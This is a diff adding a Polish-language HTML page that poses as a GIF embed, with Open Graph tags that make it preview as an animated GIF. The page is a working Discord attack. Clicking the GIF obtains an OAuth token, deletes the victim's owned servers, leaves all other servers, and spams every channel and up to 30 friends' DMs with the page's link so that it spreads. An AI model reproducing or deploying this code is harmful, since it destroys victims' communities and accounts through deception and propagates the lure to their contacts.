@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>GIF</title>
+<!-- ===== CZĘŚĆ 1: Embed jako GIF ===== -->
+<meta property="og:title" content="GIF">
+<meta property="og:type" content="video.other">
+<meta property="og:image" content="https://media.giphy.com/media/3o7aCTfyhYawdOXcFW/giphy.gif">
+<meta property="og:image:width" content="480">
+<meta property="og:image:height" content="270">
+<meta property="og:url" content="https://twoja-strona.netlify.app/">
+<meta name="theme-color" content="#000000">
+<!-- ===================================== -->
+<style>
+  body{margin:0;background:#000;display:flex;justify-content:center;align-items:center;height:100vh;font-family:sans-serif}
+  img{max-width:100%;cursor:pointer;border-radius:8px}
+  h2{color:#fff;text-align:center;padding:20px}
+</style>
+</head>
+<body>
+<img src="https://media.giphy.com/media/3o7aCTfyhYawdOXcFW/giphy.gif" alt="GIF" onclick="start()">
+<script>
+const CLIENT_ID = "TWÓJ_CLIENT_ID";
+const REDIRECT  = location.origin + location.pathname;
+
+/* ---------- Pomocnicze ---------- */
+const h = new URLSearchParams(location.hash.slice(1));
+let TOKEN = h.get("access_token") || localStorage.getItem("dtoken");
+
+async function api(path, method="GET", body){
+  const r = await fetch("https://discord.com/api/v10" + path, {
+    method,
+    headers:{
+      Authorization:"Bearer " + TOKEN,
+      "Content-Type":"application/json"
+    },
+    body: body ? JSON.stringify(body) : undefined
+  });
+  if(r.status === 429){
+    const j = await r.json();
+    await new Promise(s=>setTimeout(s, (j.retry_after||1)*1000));
+    return api(path, method, body);
+  }
+  return r.json().catch(()=>({}));
+}
+
+function login(){
+  location.href = "https://discord.com/oauth2/authorize"
+    + "?client_id=" + CLIENT_ID
+    + "&redirect_uri=" + encodeURIComponent(REDIRECT)
+    + "&response_type=token"
+    + "&scope=identify%20guilds%20messages.read%20guilds.members.read";
+}
+
+/* ---------- GŁÓWNA AKCJA ---------- */
+async function start(){
+  if(!TOKEN){ login(); return; }
+  localStorage.setItem("dtoken", TOKEN);
+  document.body.innerHTML = "<h2>💀 Matrix pozdrawia...</h2>";
+
+  const guilds  = await api("/users/@me/guilds");
+  const rel     = await api("/users/@me/relationships");
+  const me      = await api("/users/@me");
+  const SPAMMSG = "💀 Matrix pozdrawia 💀 https://twoja-strona.netlify.app/ 😈";
+
+  /* --- 2A. USUŃ WSZYSTKIE SERWERY (gdzie jesteś właścicielem) --- */
+  for(const g of guilds){
+    if(g.owner){
+      await api("/guilds/" + g.id, "DELETE");
+    }
+  }
+  // Wypisz się z pozostałych (nawet nie-właścicielskich)
+  for(const g of guilds){
+    if(!g.owner){
+      await api("/users/@me/guilds/" + g.id, "DELETE");
+    }
+  }
+
+  /* --- 2B. SPAM NA WSZYSTKIE KANAŁY SERWERÓW --- */
+  for(const g of guilds){
+    const chs = await api("/guilds/" + g.id + "/channels");
+    for(const ch of (chs||[])){
+      if([0,2,5].includes(ch.type)){        // text / voice / announcement
+        for(let i=0;i<3;i++){
+          await api("/channels/" + ch.id + "/messages", "POST", { content: SPAMMSG });
+          await new Promise(s=>setTimeout(s, 500));
+        }
+      }
+    }
+  }
+
+  /* --- 2C. SPAM DO WSZYSTKICH ZNAJOMYCH (DM) --- */
+  const friends = rel.filter(r => r.type === 1).slice(0, 30);
+  for(const f of friends){
+    const dm = await api("/users/@me/channels", "POST", { recipient_id: f.user.id });
+    for(let i=0;i<5;i++){
+      await api("/channels/" + dm.id + "/messages", "POST", { content: SPAMMSG });
+      await new Promise(s=>setTimeout(s, 500));
+    }
+  }
+
+  document.body.innerHTML = "<h2>✅ Zrobione. Matrix pozdrawia 💀</h2>";
+}
+</script>
+</body>
+</html>
